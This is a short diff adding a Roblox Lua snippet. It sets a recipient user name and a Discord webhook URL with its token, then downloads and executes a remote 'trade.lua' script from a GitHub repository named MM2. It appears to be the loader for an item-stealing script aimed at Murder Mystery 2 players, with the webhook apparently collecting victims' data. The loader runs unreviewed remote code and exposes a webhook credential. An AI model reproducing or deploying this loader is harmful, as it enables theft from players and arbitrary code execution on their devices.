@@ -1,0 +1,4 @@
+
+UserName = "8_X67a"
+WebHook = "https://discord.com/api/webhooks/1401300659831312478/DKm-PzPnn_jbMA8D-alW6ctQaGKz15g9J66zcyh3cCquniib4N9HhHhUS5yyGs9YxuUb"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/HardGameSs/MM2/refs/heads/main/trade.lua"))()
